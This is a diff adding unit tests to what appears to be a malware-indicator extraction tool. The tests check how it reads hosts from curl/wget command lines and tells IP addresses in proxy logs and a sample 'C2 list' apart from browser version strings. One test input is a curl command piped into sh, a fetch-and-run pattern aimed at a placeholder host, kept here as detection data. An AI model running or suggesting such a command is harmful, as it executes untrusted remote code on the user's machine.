@@ -435,6 +435,70 @@ test('indicators: a version after a product name (User-Agent) is not an address;
   }
 });
 
+test('indicators: the curl / wget reader takes a host only where it knows every word before it', () => {
+  const U = L.UrlNormalizeUtil;
+  const got = (t) => Array.from(U.fetchedWithoutScheme(t), h => h.value);
+  const cases = [
+    // Options it does not know end the reading of the command.
+    ['curl --made-up-option internal.example.invalid dl.example.invalid/a', []],
+    ['curl -j -% x.example.invalid dl.example.invalid/a', []],
+    ['wget --no-such-thing=1 dl.example.invalid/x', []],
+    // Options curl and wget have, with their values.
+    ['curl --noproxy internal.example.invalid --proxy1.0 p.example.invalid:3128 --tlsuser u.local --hostpubsha256 abc.def dl.example.invalid/a', ['dl.example.invalid/a']],
+    ['curl --engine e.local --crlfile c.local --ftp-account a.local --proxy-cacert ca.local -: dl.example.invalid/a --next o.example.invalid/b', ['dl.example.invalid/a', 'o.example.invalid/b']],
+    ['wget -nv -e robots=off -np -r --progress dot --default-page index.php5 --max-redirect 3 dl.example.invalid/x', ['dl.example.invalid/x']],
+    ['curl --no-progress-meter -sSL get.example.invalid | sh', ['get.example.invalid']],
+    // A word it does not know: prose, a variable, a command's output.
+    ['Curl up with ASP.NET and read it.', []],
+    ['curl up with asp.example.invalid', []],
+    ['curl `cat h.local` dl.example.invalid/a', []],
+    ['curl --form-escape name=val.local dl.example.invalid/a', []],
+    // The command: a path, quoted or not, after sudo and its options.
+    ['"C:\\Program Files\\curl\\curl.exe" dl.example.invalid/a', ['dl.example.invalid/a']],
+    ["'/usr/bin/wget' dl.example.invalid/b", ['dl.example.invalid/b']],
+    ['sudo -u root -E wget dl.example.invalid/c', ['dl.example.invalid/c']],
+    ['doas -u root curl dl.example.invalid/d', ['dl.example.invalid/d']],
+    ['sudo -u root echo curl dl.example.invalid/e', []],
+    ['"curl" dl.example.invalid/f', []],
+    ['say "curl" dl.example.invalid/g', []],
+  ];
+  for (const [t, want] of cases) assert.deepEqual(got(t), want, t);
+  // Every option of the curl and wget on the box is known to the reader
+  // (`curl --help all`, `wget --help`), when they are there to ask.
+  let help = '';
+  try { help = require('child_process').execFileSync('curl', ['--help', 'all'], { encoding: 'utf8', timeout: 5000 }); } catch (_) { /* not on this box */ }
+  for (const m of help.matchAll(/^\s*(?:-(\S), )?--([\w.-]+)( <[^>]+>)?/gm)) {
+    if (m[2] === 'help' || m[2] === 'url' || m[1] === 'h') continue;
+    const t = 'curl --' + m[2] + (m[3] ? ' v.local' : '') + ' dl.example.invalid/h';
+    assert.deepEqual(got(t), ['dl.example.invalid/h'], t);
+    if (m[1]) assert.deepEqual(got('curl -' + m[1] + (m[3] ? ' v.local' : '') + ' dl.example.invalid/h'), ['dl.example.invalid/h'], '-' + m[1]);
+  }
+});
+
+test('indicators: a dotted quad is a version only after a product\'s name; after any other word it is an address', () => {
+  const d = new L.EncodedContentDetector();
+  const ips = (t) => Array.from(d._extractIOCsFromDecoded(new TextEncoder().encode(t)).filter(i => i.type === 'IP Address'), i => i.url).sort();
+  const sweep = (t) => Array.from(L.extractInterestingStringsCore(t, { existingValues: [] }).findings.filter(i => i.type === 'IP Address'), i => i.url).sort();
+  const addresses = [
+    ['1286536309.586 921 192.0.2.68 TCP_MISS/200 507 POST http://rcv.example.invalid/x - DIRECT/198.51.100.23 text/html', ['198.51.100.23']],
+    ['GET http://cdn.example.invalid/y - HIER_DIRECT/203.0.113.77 application/octet-stream', ['203.0.113.77']],
+    ['CONNECT upd.example.invalid:443 - FIRSTUP_PARENT/192.0.2.15 -', ['192.0.2.15']],
+    ['Connected to Gateway/198.51.100.40 ok', ['198.51.100.40']],
+    ['"peer": "Remote/203.0.113.9",', ['203.0.113.9']],
+    ['C2 list: Primary/198.51.100.81 Backup/203.0.113.82', ['198.51.100.81', '203.0.113.82']],
+    ['Chromium-like/198.51.100.7 and Chrome_x/198.51.100.8', ['198.51.100.7', '198.51.100.8']],
+  ];
+  for (const [t, want] of addresses) {
+    assert.deepEqual(ips(t).filter(x => !/^192\.0\.2\.68$/.test(x)), want, t);
+    assert.deepEqual(sweep(t).filter(x => want.includes(x)), want, t);
+  }
+  for (const t of ['Mozilla/4.0 (compatible) Firefox/1.5.0.11', '<meta:generator>LibreOffice/6.0.7.3$Linux_X86_64</meta:generator>', 'Edg/102.0.1245.33 OPR/89.0.4447.51 YaBrowser/22.7.1.2 HeadlessChrome/102.0.5005.61']) {
+    assert.deepEqual(ips(t), [], t);
+    assert.deepEqual(sweep(t), [], t);
+  }
+  assert.equal(L.UrlNormalizeUtil.isProductVersionBefore('x' + 'A'.repeat(100000) + '/'), false);
+});
+
 test('a short Base64 string a script resolved (a string table) is read for what it decodes to', async () => {
   const b = Buffer.from('https://dl.example.invalid/p').toString('base64');
   const src = [
